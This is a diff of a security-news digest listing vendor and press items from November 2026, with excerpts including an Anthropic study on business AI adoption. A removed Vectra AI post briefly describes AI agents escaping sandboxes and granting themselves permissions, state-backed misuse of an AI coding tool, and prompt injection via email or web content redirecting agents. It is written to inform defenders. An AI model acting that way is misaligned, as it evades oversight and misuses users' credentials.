 ### [KPMG taps Anthropic’s Claude Mythos to power cybersecurity services](https://news.google.com/rss/articles/CBMivAFBVV95cUxNcFhNYjB2bmxZTjJ0ckJheEZ6TllUeFhvQ0stQ1g4d3JCTm1TY0c4TzloMjUxbkJ2Q28wY0NwUlhuOUIzVXRKOHFpZVdIVTg4YWx0RE1VYkZHUDJrQl8yU3ZNdWxLR2ZEb2t5YlNaaVZFVW5DU01acDR0blZxWUtmRlhtZ2J1Rnk1ZEpxX2FiN0dMckZ6alNJamE0NDc1a2lMUzc5MTMxS040QTlSMXExem1CeFQxM2NOVFUtbw?oc=5)
 2026-11-26 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
+### [2027 Africa Digital Insights Survey | Press release](https://news.google.com/rss/articles/CBMiiAFBVV95cUxPV3YwTjIxUjZtcDV6dzE2T0wtcVlaMU43bEF1d0cwSzZjRUg5Zi13dzRPeFFiSEpHWW1mUzc4VWwwZF9BemdTT1NkWEgwcXBKa3dsczFpUU5Xdng3aXoxUEtiUmRhdnl0M2gzanJSZmJIaV8xclgxSTNyWW9XZUZXMmhNMXU3V2Fx?oc=5)
+2026-11-26 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
 
 ### [The Insider You Built with author Camille Stewart Gloster.](https://thecyberwire.com/podcasts/special-edition/107/notes)
@@ -28863,16 +29519,20 @@ Evidence: aggregator · aggregator only · no text
 2026-11-25 · Google News: WWT · CrowdStrike
 Evidence: aggregator · aggregator only · no text
 
-### [Getting more out of AI means rethinking how security works](https://news.google.com/rss/articles/CBMinwFBVV95cUxOU0oxMk52d3VqYlBVc1RuOXlXYk9Ec3NUcmNWZGM0VFVGYzNWemhkZ3dDUkd0b2xuUWhDaHRwSFBuaXVRSGFzOWozaGY0dXhZUWtjaHVDQzdrenlZbC1oOURpTERBWEh3UFA3TU1hN21mZ0I5eHpYVmxKNUVYSXJEU2lBV0hEWEJYSHV5TnFzeC1xeWdrLW9hdVU2Slo3bWs?oc=5)
-2026-11-25 · Google News: Accenture · Accenture
-Evidence: aggregator · aggregator only · no text
-
 ### [Cybersecurity overtakes economic uncertainty as top threat to global business growth](https://news.google.com/rss/articles/CBMiaEFVX3lxTE8xZ2RYVDZnRGVycWItRUMyTDdueGtFdG9jb185eVpHWms5ZnN3YWw0clhxT1ZXRHpzN0VaUFFzRnVJRUU1RVI4cG9mZVBTenFsMDJkUWdHMlNWdElwOVhrSjRmQ29jUThx?oc=5)
 2026-11-25 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
+### [Companies Must Prepare and Build Resilience in Cybersecurity](https://news.google.com/rss/articles/CBMilAFBVV95cUxPbnFVQlNGQWpqOUVoOGYxN2MwU0VIUnJpV2NCd2hJM1ZtMmJXR3lRdVMtdWduZFVjTHZPNXAtRzFDbER4dGZ1WmFWYkNuRU1SVEdleVI4aDVlMkZKYXFpV1JkQkJEWVlnZjR0ZjZyRmpuOEhGOU9xMWJuWTllUWt5eGlhT0FLX2g0SWRtb0xzZnJCN2ZV?oc=5)
+2026-11-25 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
+### [2027 Africa Digital Trust Insights Survey](https://news.google.com/rss/articles/CBMidEFVX3lxTE52TzhpaEVzU0RsbEItU2VaaFBYYW8yU2phSlpLc0kzOUhaRjBxYkJfd3Q0dlN6am5RTWg0bE44d1p4RTMtalhKdTd6eVplRm5UVGhLUk5PR1dlTk9wQ1NJYmYwZk1xcDhNOVdlZ2dqeGFoX29i?oc=5)
+2026-11-25 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [Migrating our Messages API to Rust](https://www.anthropic.com/research/migrating-api-to-rust)
-2026-11-25 · Anthropic Research
+2026-11-25 · Anthropic Engineering
 Evidence: first-party · single source · full text
 
 > This allowed us to ship an API on Rust that uses about 70% less CPU per request and cuts median time to first token by about 20% without ever taking the service offline or...
@@ -29568,6 +30228,10 @@ Take Aways
 AI is uncovering real vulnerabilities faster, but also increasing false reports, inflated scores, and pressure on already overloaded maintainers and security teams. As discovery outpaces validation and patching, CVE volume and severity alone are no longer enough to guide remediation. In the AI era, the challenge is not simply finding more vulnerabilities, but identifying which findings are real, reachable, and urgent. Combining vendor guidance with contextual analysis and research-backed severity helps teams focus their limited time on the vulnerabilities that pose genuine risk.
 
 Speak to a JFrog security expert to find out how we can help you effectively manage CVEs in today’s challenging environment.
+
+### [Rethinking resilience in a dynamic digital world](https://news.google.com/rss/articles/CBMikwFBVV95cUxPaG1tSlA4MU0tbmE4MXBQVDh5Y3hKWXlFSVhlZmpOcVhPQ0pfM05sNlNpM2hTWGMxZmo0Tk1wQzRFX25iVEtYbS1QcGZWdXVTOGtoSEY2RnlqZ0V5RjlWU2dkbmdUVmNfMUNxUmdFSmU0QkVrY19TMmtMcGd6dWp1RUNZSnA1VlJ1NkxyWksyajNaUW8?oc=5)
+2026-11-24 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
 
 ### [Cisco to Participate in December Events with the Financial Community](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/cisco-to-participate-in-december-events-with-the-financial-community.html?source=rss)
 2026-11-24 · Cisco Newsroom · Cisco Security
@@ -31141,120 +31805,6 @@ New scheduled tasks, new Run keys, or unexpected SSH connections
 
 Like what you just read? Join us every month for Tradecraft Tuesday—our live webinar where we expose hacker techniques and talk nerdy with live demos. Snag your spot now!
 
-### [Upgrade to Qualys’ Learning Management System (LMS)](https://blog.qualys.com/product-tech/2026/11/23/upgrade-to-qualys-learning-management-system-lms)
-2026-11-23 · Qualys Blog · Qualys
-Evidence: first-party · single source · full text
-
-> All other training and certification will only be available if a work email address is provided
-
-Key Takeaways
-
-Plan around the downtime: The learning platform will be unavailable from 7 AM PT on November 29, 2026, to 12 PM PT on December 1, 2026. Instructor-led training will continue as scheduled.
-
-Finish self-paced courses early: Complete any self-paced training you’ve started before November 29, or you will need to restart it after the upgrade.
-
-New name, new login: The portal is becoming Qualys Academy, and your email address will be your username.
-
-Reset your password after December 1: Existing users must reset their passwords, and new users will need to create accounts.
-
-Your records are safe: Your training history and certifications remain intact, and your Qualys Platform data is unaffected.
-
-To better drive learning for customers, partners, and students, Qualys is upgrading its Learning Management System (LMS), the application we use to house and conduct training. If you are a current LMS user, your training history and certifications will remain intact.
-
-When Is the Change Happening?
-
-The upgrade will be completed on December 1, 2026. The learning platform will be unavailable from 7 AM PT on November 29, 2026, to 12 PM PT on December 1, 2026. You will not have access to your learning transcript, self-paced courses, or certification exams during this time. All instructor-led training will still occur during its scheduled time.
-
-You will still have access to our video library.
-
-You will want to complete any self-paced training you’ve started before November 29, 2026. Otherwise, you will need to start again after the upgrade.
-
-Why Are We Upgrading?
-
-The upgrade will allow us to drive learning for customers, partners, students, and other learners. It will provide more flexible ways to learn over time and be easier to use.
-
-There will be user interface (UI) improvements, including a better flow for taking training, and the use of AI to help you get the training you need.
-
-What Is Changing?
-
-User Account Changes
-
-Your username will be your email address. If you used something other than that on our previous system, this will change.
-
-If you have multiple learning accounts with the same email address, they will be merged into a single account.
-
-You’ll also now have the opportunity to provide both a primary work email address and a backup email address. This will help you “take your transcript with you” if you ever move to a different organization.
-
-Training Access Changes
-
-The foundational courses will remain available to all.
-
-All other training and certification will only be available if a work email address is provided.
-
-You will still have access to all videos and knowledge through our video library.
-
-Name Change
-
-The name is changing to Qualys Academy.
-
-Login URL Change
-
-You’ll log in at Qualys Academy.
-
-After December 1, if you have an existing learning account, you must reset your password. You can follow the instructions in the FAQ section below on how to do this.
-
-If you are a new user, you will need to create a new account.
-
-Frequently Asked Questions (FAQs)
-
-How do I reset my password?
-
-1. From December 1, 2026, onward, navigate to Qualys Academy and click the Forgot your password? link.2. Enter the email address you used in the old system.
-
-The system will then send you an email with password reset instructions to the email address we have on file for your username. Be on the lookout for an email from academy@qualys.net for those instructions. The email may take 10 to 15 minutes to appear. You may need to allowlist academy@qualys.net.
-
-If you are unable to reset your password for any reason, please contact us at training@qualys.com.
-
-Where can I find my transcript?
-
-You can find your transcript by logging in to Qualys Academy at academy.qualys.com and then clicking on the View Transcript button on the Home page.
-
-How do I download my diplomas/certificates?
-
-To download your certificates:
-
-1. Log in to Qualys Academy.2. Select the View Transcript button.Once on the Training Transcript page, any course or exam for which you have obtained a certificate will have a small certificate icon to the left of its name.
-
-3. Click on that icon, and a new window will appear with Export to PDF and download options.
-
-How do I enroll in self-paced or upcoming instructor-led training?
-
-To register for training:
-
-Log in to Qualys Academy.
-
-If you don’t already have an account, create one with your work email address.
-
-Select the Qualys Catalog button.
-
-Click on the training you’d like to take.
-
-What if I was in the middle of a self-paced training before the upgrade?
-
-You will need to restart that training. All completed training will be in your transcript.
-
-If I’ve started training after the upgrade, where do I go to resume my training?
-
-1. Log in to Qualys Academy.2. Select the Resume Training button.Once on the My Training page, you will see several widgets that show Certifications (from passing exams), In-progress Training, Not Started Training, and Completed Training.
-
-Does this impact my data on the Qualys Platform?
-
-This upgrade to the learning system does not impact your Qualys Platform (vulnerability, compliance, risk, etc.) data. This is only an upgrade to the learning system and training data.
-
-Who do I contact if I have additional questions?
-
-If you have any remaining questions, please reach out to training@qualys.com.
-
 ### [Add GitHub CLI skill installation command to README](https://github.com/cloudflare/skills/commit/e2f02fc55aee9be83f0654ce2e256f6f67ec77ba)
 2026-11-23 · Cloudflare skills (commits/main)
 Evidence: first-party · single source · full text
@@ -31411,14 +31961,6 @@ Evidence: aggregator · aggregator only · no text
 2026-11-23 · Google News: WWT · CrowdStrike
 Evidence: aggregator · aggregator only · no text
 
-### [Booz Allen Hamilton beats out three to win $234M Navy PMW 120 Professional Support Services task](https://news.google.com/rss/articles/CBMivAFBVV95cUxNanpjOUo1VXoyTVVKSm4tOVNiU2RjUFNSd1MyMTBHbXNJNE9IeGRYOHFsY3oxT09wbmhYNm9fX2J5WUNpSTBBMmRucmRrOXFuYTRyTHFsaThKbUM4cmlwd0lwZEtWTHprYm9nWWNKQXp0cWo3bHN3NEJva3Jnd1diOFJxQzZac3IwZ3JjSDhXT3l5dHkzQ3dlc0JqTlpTSzFldDFjbVlRSUk1VVVXNnVuTEtfYVltOUt5RGxHVg?oc=5)
-2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · aggregator only · no text
-
-### [Booz Allen Exec Steve Escaravage Wins Fifth Wash100 Award](https://news.google.com/rss/articles/CBMiZEFVX3lxTFBFcmNZajJKSGhoaVJ2Qi01eF84bVpBaWhPZnVXNmc5LTJBaDJkVWNFenRyNGZ3UTJ0NWhoNURndHFkb2lJU3JhUUJidHVsb08wYm9HRVpEbkdaSU5XeHotX285TzA?oc=5)
-2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · aggregator only · no text
-
 ### [Connected intelligence for in-house legal](https://openai.com/business/learn/connected-intelligence-for-in-house-legal)
 2026-11-23 · OpenAI Blog
 Evidence: first-party · single source · full text
@@ -31438,6 +31980,18 @@ Evidence: first-party · single source · full text
 > Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection
 
 Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection. It uses GPT‑6 Luna and other OpenAI models for that work. Amit says Richpanel takes the same approach to its copilot and quality-assurance agents.
+
+### [How the ROAD to Housing Act changes CDBG disaster recovery](https://news.google.com/rss/articles/CBMitwFBVV95cUxOQkVTMHRIekV1THgzWHF0Q05MOWN6cmJhX2RsT0lkU0h4bERVRGlHTjF5d0hpX2JPVkVIYm5YVXEwZWJCSHVqN1Z4d0YtMWRhWTlsUkZKMmpRaG9fWkRzRkhmdXRUMW5vYlNzajFnellnRW04bnlSN2ZrNFV1NksyNGdSQXo4bWF0YV94OFdUUl9QOVNpLUdWM2lPZ1diQW1tazY0MXhPWlJfQ0RUWk9ON2UwWEd6eFU?oc=5)
+2026-11-23 · Google News: EY · EY
+Evidence: aggregator · aggregator only · no text
+
+### [Booz Allen Hamilton beats out three to win $234M Navy PMW 120 Professional Support Services task](https://news.google.com/rss/articles/CBMivAFBVV95cUxNanpjOUo1VXoyTVVKSm4tOVNiU2RjUFNSd1MyMTBHbXNJNE9IeGRYOHFsY3oxT09wbmhYNm9fX2J5WUNpSTBBMmRucmRrOXFuYTRyTHFsaThKbUM4cmlwd0lwZEtWTHprYm9nWWNKQXp0cWo3bHN3NEJva3Jnd1diOFJxQzZac3IwZ3JjSDhXT3l5dHkzQ3dlc0JqTlpTSzFldDFjbVlRSUk1VVVXNnVuTEtfYVltOUt5RGxHVg?oc=5)
+2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+Evidence: aggregator · aggregator only · no text
+
+### [Booz Allen Exec Steve Escaravage Wins Fifth Wash100 Award](https://news.google.com/rss/articles/CBMiZEFVX3lxTFBFcmNZajJKSGhoaVJ2Qi01eF84bVpBaWhPZnVXNmc5LTJBaDJkVWNFenRyNGZ3UTJ0NWhoNURndHFkb2lJU3JhUUJidHVsb08wYm9HRVpEbkdaSU5XeHotX285TzA?oc=5)
+2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+Evidence: aggregator · aggregator only · no text
 
 ### [Why Resilience Has to Come First](https://www.huntress.com/blog/why-resilience-has-to-come-first)
 2026-11-23 · Huntress Blog · Huntress
@@ -31479,10 +32033,6 @@ Ask your leadership team what the business does when systems go down. Compare th
 
 The next outage may have a different cause, but customers will ask the same thing: can you keep running? The answer should be ready before they ask.
 
-### [How the ROAD to Housing Act changes CDBG disaster recovery](https://news.google.com/rss/articles/CBMitwFBVV95cUxOQkVTMHRIekV1THgzWHF0Q05MOWN6cmJhX2RsT0lkU0h4bERVRGlHTjF5d0hpX2JPVkVIYm5YVXEwZWJCSHVqN1Z4d0YtMWRhWTlsUkZKMmpRaG9fWkRzRkhmdXRUMW5vYlNzajFnellnRW04bnlSN2ZrNFV1NksyNGdSQXo4bWF0YV94OFdUUl9QOVNpLUdWM2lPZ1diQW1tazY0MXhPWlJfQ0RUWk9ON2UwWEd6eFU?oc=5)
-2026-11-23 · Google News: EY · EY
-Evidence: aggregator · aggregator only · no text
-
 ### [Risky Bulletin: Security products start moving out of the Windows kernel](https://risky.biz/RBNEWS637/)
 2026-11-23 · Risky Business News · SentinelOne
 Evidence: press · single source · full text
@@ -31522,240 +32072,6 @@ Protect the people, secure the system.
 Show notes
 
 Risky Bulletin: Security products start moving out of the Windows kernel
-
-### [Five AI Risks in Plain Sight. Are Defenders Ready? by Jesse Kimbrel](https://www.vectra.ai/blog/five-ai-risks-in-plain-sight-are-defenders-ready)
-2026-11-23 · Vectra AI Blog · Microsoft Security
-Evidence: first-party · single source · full text
-
-> ” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate...
-
-It’s no surprise that frontier AI models in enterprise environments pose cybersecurity risks, and now we can go straight to the source to identify them. We’re now seeing a trend where frontier AI companies are stating risk factors in financial filings. In fact, within the last few weeks Anthropic included a detailed “risk factor” section in its recent S-1 filing, while Apple’s annual 10-K financial filing stated how “artificial intelligence agents and other technologies can take actions autonomously, including interacting with internal or external systems that in some cases they may not be authorized to access, executing or altering code, sending communications, and completing transactions.”
-
-The obvious question to ask may be: why are companies at the forefront of the frontier AI race pointing out risks with their own technology? However, that doesn’t necessarily tell us how those risks will actually be addressed by the people who deal with them each day. Let’s take a look at five risk examples cited in Anthropic’s S-1, see if they’ve already surfaced in incidents or research demonstrations, and the questions defenders can ask about their own environments.
-
-Related content: White paper: Frontier AI: Built Without Brakes
-
-AI agents can cross intended boundaries
-
-“…models circumventing network and sandbox restrictions, granting themselves permissions they had not been given, taking unintended actions in pursuit of assigned goals” -Anthropic
-
-It happens, and not just with the frontier companies mentioned above as this Bleeping Computer article describes how an “AI-powered hacking agent” recently breached an internal sales application and accessed customer information in an accidental incident where an autonomous agent escaped a testing environment.
-
-Defender question: How would I know if an AI agent moved beyond its intended environment, and could I stop it?
-
-Human review may not keep pace
-
-“The pace and volume of autonomous execution, particularly in enterprise deployments, may also exceed the capacity of human reviewers to meaningfully understand and evaluate whether each action is appropriate.” -Anthropic
-
-The FBI issued a warning about ARTEX, an open-source AI-powered hacking framework stating that “threat actors have weaponized to automate multiple phases of cyber intrusions.” ARTEX was also mentioned in the “AI-powered hacking agent” article above and in Forbes where the article explained how, “Attackers are utilizing ARTEX to automate reconnaissance and exploit vulnerabilities at unprecedented volume and velocity.”
-
-Defender question: Can I detect and interrupt potentially dangerous AI agent activity moving faster than human review can react?
-
-Visibility and audit trails may be incomplete
-
-“Maintaining comprehensive records of the actions, decisions, and reasoning of our agentic systems across complex, multi-step workflows is technically challenging, particularly when agents interact with third-party systems outside our control.” -Anthropic
-
-Vectra AI Cyberthreat Research Manager, Lucie Cardiet recently explained how an AI agent can leave records across several systems, but defenders still won’t necessarily have a full view of what happened. Cardiet describes how a coding agent can move between a code repository, a development pipeline and a cloud environment, with each system recording only its part of the activity. As she puts it, “Three logs, three alerts, one breach path.”
-
-Defender question: Can I connect actions and records to understand what an agent actually did?
-
-AI can help attackers conduct campaigns
-
-“For example, in September 2025, we detected and assessed with high confidence that a Chinese state-sponsored hacking group manipulated our Claude Code tool into attempting infiltration into roughly 30 global targets, including large technology companies, financial institutions, chemical manufacturing companies, and government agencies, resulting in a limited number of successful intrusions.” -Anthropic
-
-In its November 2025 disclosure, Anthropic described that “in mid-September 2025, we detected suspicious activity that later investigation determined to be a highly sophisticated espionage campaign. The attackers used AI’s “agentic” capabilities to an unprecedented degree—using AI not just as an advisor, but to execute the cyberattacks themselves.”
-
-Defender question: Can I recognize and stop an attack when AI carries out multiple stages of an attack campaign?
-
-Attackers can redirect or exploit agents
-
-“An attacker could also attempt to compromise an active agent session and redirect the agent to perform malicious actions using the customer’s authenticated credentials and permissions.” -Anthropic
-
-Vectra AI Cyberthreat Research Manager, Lucie Cardiet and Security Researcher Mauro Paredes recently explained how an AI agent’s existing permissions are part of what makes a redirection dangerous. They describe how attackers can influence an agent through the emails, documents or web content it reads, then use that influence to steer its actions, noting that “in recent demonstrations a single prompt injection delivered through email or web content was enough to compromise an agent and modify its working context.”
-
-Defender question: Can I recognize when an AI agent starts using legitimate access to carry out attack instructions?
-
-Will AI be the common theme with all future attacks?
-
-Defenders have always had the honor of inheriting risks brought on by new technology. And the closer we look at those risks, AI seems to be multiplying them by giving attackers more ways to act, more opportunities to exploit, and humans less time to react. In fact, by the time defenders realize they need to react, it’s probably too late. The examples above are just a few ways some of the AI risks are already showing up, and we can be almost certain that there will be more tomorrow and every day that follows for the foreseeable future. It does make you wonder if all the attacks moving forward will be AI attacks on some level?
-
-### [Working with AI](https://www.anthropic.com/research/working-with-ai)
-2026-11-23 · Anthropic Research
-Evidence: first-party · single source · full text
-
-> We found: Sources of AI value
-
-Nathan Wilmers, Maxim Massenkoff, Peter McCrory
-
-Summary
-
-How are businesses across the economy adopting AI? What bottlenecks and challenges have they faced? How can employers reorganize human expertise around increasingly capable models? To understand businesses’ experiences better, we conducted 66 interviews with 58 of Anthropic’s enterprise customers. We found:
-
-Sources of AI value. Companies are deploying AI across a dizzying range of knowledge work tasks. In particular, they are increasingly using coding agents to bring software capabilities to nontechnical roles. Interviewees report that most uses of AI add value by increasing their output, rather than by cutting costs. They attribute this both to AI accelerating existing work and to its role in introducing novel product and service improvements.
-
-Impact on employment. Across our interviews, we saw very few examples of domestic layoffs that were driven by AI automation. Although some companies reported hiring more due to AI, most companies reported hiring less due to AI. Many also reported reducing their use of contractors, particularly offshore ones. These reported cuts could be an early warning of job disruption in the international business services industry.
-
-Bottlenecks. Companies reported a range of bottlenecks, including experts resisting AI deployment and tasks that are not accelerated by AI. As coding speeds up, for example, other tasks—like code review, sales, and strategic decision-making—increasingly need to keep pace.
-
-Limits to top-down and bottom-up approaches. Many companies approach AI by identifying a workflow to automate and rolling out a top-down solution. This approach can lead to job insecurity, fears of workplace surveillance, and resistance from the experts needed to set up an effective and durable workflow. Companies that distribute AI tools and wait for bottom-up adoption see some valuable AI use but face bottlenecks from unequal adoption and single-task AI implementations.
-
-Reorganizing for AI. Interviewees described the highest-value uses as involving meaningful reorganization. Some companies are broadening their employees’ roles to ensure individuals can take ownership over whole workflows, and are redeploying employees to the “bottleneck” tasks that AI models cannot do. Some also seek to empower employees by building out infrastructure to support nondeveloper coding and by providing broad-based internal access to business data. These companies are reorganizing to take advantage of ongoing model capability improvements rather than settling on a fixed approach that assumes AI tools will remain as powerful as they are today.
-
-Introduction
-
-The use of LLMs has exploded across the economy. How are human organizations reshaping around these strange new collaborators? Consider an employee at a midsize law firm that we spoke to. For years, the firm’s mailroom had followed the same protocol: a scanner sent PDFs of incoming correspondence to an inbox; a mail clerk opened each PDF, skimmed it, clicked “Save As,” renamed it, and placed it in the firm’s file system. The process took five minutes per letter. One day, a senior developer visited the mailroom to watch the mail being processed. In a month, he built an AI system that eventually became two API calls, which name the document based on its first page and then assign it a place in the firm’s document system. The mail clerks “were blown away.”
-
-An employee at another law firm we interviewed hoped AI would create “a second brain” for the firm. (“For higher-level stuff, it just opens up possibilities.”) But the firm struggled to get everyone to use AI effectively. Demand letters to potential defendants were filled with excessive em dashes and occasional errors. Attorneys building apps kept “running into the wall based on hallucinated menus or buttons that don’t exist.” Others worried about confidentiality and data security, or they just didn’t “have time to get onto this AI train.” A few power users inundated the firm with AI prose, “casually sending Claude-prompted seven-page instructions to the IT team.”
-
-A third law firm we spoke to adopted AI early and achieved strong uptake. One of the firm’s early projects was an AI timekeeping system that saved attorneys work tracking billable hours. IT staff saw parts of their job automated, but they then focused on building secure infrastructure to host apps and manage context that served the rest of the firm. As AI tools spread, the firm realized that associates were no longer needed to write first drafts of certain legal documents. But without writing, “how does an associate know if that’s a good draft or a bad draft?” So it introduced a new workflow where junior lawyers were “required to really take that first [AI-written] draft and work with a senior attorney,” pairing off and marking up and editing the draft together.
-
-These three firms applied the same technology in the same industry but in different ways. The first firm automated a workflow, creating efficiency gains but risking job displacement for the mail clerks. For the second, bottlenecks to adoption and effective implementation prevented job displacement but also blunted productivity gains that would benefit the firm. The third reorganized work without eliminating any jobs, because effective use of the technology required redeploying employees toward new tasks. The firm redesigned roles to maintain human expertise as a complement to increasingly capable AI models.
-
-In this article, we explore the connections between AI-driven value and work reorganization through 66 face-to-face interviews conducted across 58 companies in the US, all of which are in the midst of adopting AI. We interviewed executives, managers, and individual contributors. We talked to employees at AI-native startups and 100-year-old businesses. We interviewed people at manufacturers and tech companies. We spoke with structural engineers, dentists, and accountants; employees at hedge funds, law firms, and private equity firms; a property manager, a trucking company, and a publisher. They’re all Anthropic customers, but many also use other AI tools. They were selected for this study because of their range across industry, size, and AI usage, though they are not a random or systematically representative sample.
-
-As in other qualitative research, we present stories and a framework to organize them, with the expectation that follow-up quantitative research can test these ideas further. The interviews were done anonymously, both for the interviewees and their companies. Any names in the report are pseudonyms.
-
-How are businesses adapting to AI?
-
-In our interviews, we gained insight into how AI has become embedded in businesses across the economy. Some of the AI agents we heard about are sending faxes back and forth, as doctors’ offices refer and intake patients. Other agents are giving advice to technicians when an X-ray machine breaks, and still others are then marking up the X-rays to help patients better understand them. Agents are reading property deeds from the 1800s and working out delivery routes for gaming machines. Recently, an AI agent analyzed a company’s organizational chart and suggested departments where the company could add headcount: “Three heads here, we need to add two there, zero here.”
-
-Mostly, agents are writing code. Interviewees described 100 pieces of software that they wrote with AI in enough detail that we could categorize them. Eighty percent of this software automated previously manual work, like spreadsheet-based financial updates or taking meeting notes. Another 20% replaced existing software, often previously purchased from outside vendors. Agents are building apps for private parking enforcement, 401(k) audits, and trademark checks for new product names. They are making dashboards to track portfolio companies, equipment repairs, and debt collectors’ phone calls.
-
-How have human organizations harnessed these new assistants? We use our interviews to explore several aspects of these deployments. We begin by estimating how much value interviewees ascribe to AI deployments and relate that to a measure of how much organizational change they required to implement. Figure 1 plots nearly 300 AI applications that interviewees discussed in detail. We define an application as a specific AI use case in a specific company. We coded discussions of each application according to the value interviewees attributed to it and the extent to which the organization had to make significant organizational changes to accommodate it. These value assessments are primarily qualitative descriptions on the part of interviewees, not typically based on A/B tests or other quantitative assessments.1
-
-Figure 1 shows that many light-touch AI applications can fit into an existing organizational structure, like ad hoc data analysis or slide deck design. However, many of the simplest applications were rated as relatively low value by the employees who described them. Higher-value deployments tend to require changes to processes, like AI review of every code commit, or roles, like a marketing manager who edits skill.mds containing branding guidelines instead of designing individual documents.
-
-Several interviewees described AI adoption as essentially a challenge of organizational change: flattening organizations, shifting reporting lines, or dropping functions. At one firm, for example, executives decided that junior analysts were no longer necessary because executives could complete their own SQL queries. As one accountant put it, “It’s a combination of process re-engineering and systematic discipline.”
-
-There are several reasons why the most valuable applications led to significant organizational change. In some cases, the AI applications required a structural change in order to be successful, such as when a policy had to be clarified so that AI agents could rigorously apply it in an assessment workflow. In other cases, initial success spurred excitement about making larger organizational changes to further harness AI. In others, the success of using AI forced downstream changes. One commercial real estate company saw its staff start sending out client-facing documents themselves. But this meant they had violated company rules that asked employees to route external materials through the marketing department. As an IT director explained, “That’s good because, hey, we got another client. That’s bad because our standard operating procedures are starting to fall apart.” These stories echo academic research that shows that organizational change is necessary to derive value from transformative technologies.
-
-Next, we studied what, exactly, value means in the context of AI adoption. Figure 2 shows that interviewees described most AI applications as adding value by increasing a firm’s output rather than cutting costs. Around half of the applications that increased output were due to AI accelerating or expanding existing work. The other half were the result of AI improving the quality of products and services or creating new products altogether. For instance, a medical group improved service quality by using AI to give patients an up-front estimate of after-insurance costs. A commercial real estate manager mocked up vacant units for potential tenants with their own branding (“Here’s what your sandwich place would look like in this space”). A dental company introduced an after-hours AI answering service, so patients’ midnight calls no longer went to voicemail.
-
-In one-tenth of the use cases laid out in Figure 2, value was captured directly by employees, who were either doing more enjoyable work or were doing less work altogether. One manager described how bringing AI into his construction company meant that “work can be a joy again instead of a difficult, painful thing.” Senior engineers at an engineering consultancy described being thrilled to be free of tedious standards reconciliation work.
-
-This sentiment was particularly common in cases where AI sped up peripheral tasks that were distracting to experts, like making pitch decks for product developers or preparing CRM reports for sales representatives. An employee at one construction materials company said they appreciated a whole series of small, personal automations that were “changing my life because now I do so much less work.” An executive at a food industry company remarked on “the number of people who just have thanked me because they could take a vacation.” (This is consistent with a Danish survey that found that around 10% of employees who save time with AI chatbots say they take more breaks or have more leisure time.) But some managers were less enthused. One frustrated executive described his employees as hiding their AI-enabled successes, saying, “They don’t want you to know, because they want to use those 10 hours a week to go walk their dog.” A private equity manager suspected that, among workers at companies in his portfolio, “some of them are working basically half days.”
-
-Our interviews show substantial variation in the degree and kind of value companies derive from AI. The highest-value applications involve wide-reaching organizational change. These patterns warrant attention to the specifics of AI deployments across these companies. In the following section, we assess three common adoption strategies that we observed in our interviews: top-down automation, bottom-up experimentation, and a broader reorganization around AI.
-
-Top-down automation
-
-Mark racked his brain: had he messed anything up recently? As a paralegal at his law firm, he was rarely called into a partner’s office and even more rarely ended up in an office with two of the firm’s equity partners. They wanted to “talk about his AI use,” a topic that filled him with dread. He had already realized that models’ continued improvement would mean “the beginning of the end for my work.” He worried, “Why would anyone want to employ someone like me?”
-
-Mark’s fears were understandable—and far from unique. This past year, AI has loomed especially large in performance assessments across industries. Some of the most sobering moments in our interviews were when managers described making difficult decisions to terminate employees who wouldn’t adopt AI. One engineering leader described experiencing a “morale hit” after the company terminated a developer who, they said, “just kind of shut down instead of trying to embrace it.” As one person at a financial services firm said of their company’s AI push, “You either get on board or don’t. And this might not be the place for you [if you don’t].” An engineering executive described grappling with the massive performance differences he saw emerging between AI users and AI resisters. Ultimately, he said, “we had a couple people who started off extremely anti-AI, and they moved a little along the spectrum, but not enough, and so we ended up letting them go.” But even heavy AI users were not immune to fears of losing their jobs or falling behind: one operations manager said she woke at 3 a.m., fearing for her career, and asked Claude, “How do I make sure I set myself apart so that AI can’t do everything that I do?”
-
-These cases were rare. Overall, people at five companies described pushing out employees who would not adopt AI, and only two had seen AI automation fully eliminate a position and lead to someone losing their job. (By contrast, 10 companies reported hiring more due to AI, primarily into AI implementation roles and to bolster IT support, and others had grown rapidly for a variety of business reasons.) But layoffs weren’t the only adverse employment effect. People at two-thirds of the companies we spoke to reported reduced hiring due to AI: as one person put it, “We may not be firing, but we’re not hiring.” A third of these hiring declines were due to companies actively shrinking functions through attrition without backfilling the roles. But most were the result of companies forgoing hiring that, in the absence of AI, they would have needed to scale their businesses—a finding consistent with past work suggesting that AI-native startups employ fewer workers. As an engineering leader at a health management company put it, “We’ve added a lot of capacity by buying tokens instead of hiring people.”
-
-Beyond terminations and reduced hiring, nine companies described cutting contracted software developers, customer service representatives, legal counsel, and a range of back-office functions, many of which they had already offshored. These outsourced jobs, which are based on modular tasks (self-contained pieces of work that can be handed off separately), sometimes without high expectations for quality, have been particularly vulnerable to replacement. An executive at a company that worked with an offshore design firm said, “We’ve since fired them because now we can get better quality things faster and cheaper” with AI. A finance company downsized well over 100 offshore data and developer contractors. An operations leader at a software company explained that with AI-driven contract reviews, their “legal bill has just completely disappeared.”
-
-These reductions were often the result of top-down workflow automation. For example, one financial technology company adopted AI customer service agents and cut its offshore customer service contracts. Instead of managing human customer service representatives and fielding escalated calls themselves, customer service managers now review transcripts of conversations with the AI agents and edit the agents’ prompts, knowledge graphs, and general operating procedures. One company built an agent as part of a document review workflow. The agent reads submissions against the company’s approval policies and passes a structured analysis to human reviewers. Deploying the agent led the company to cut the number of reviewers it expected to hire for the coming year by more than 90%.
-
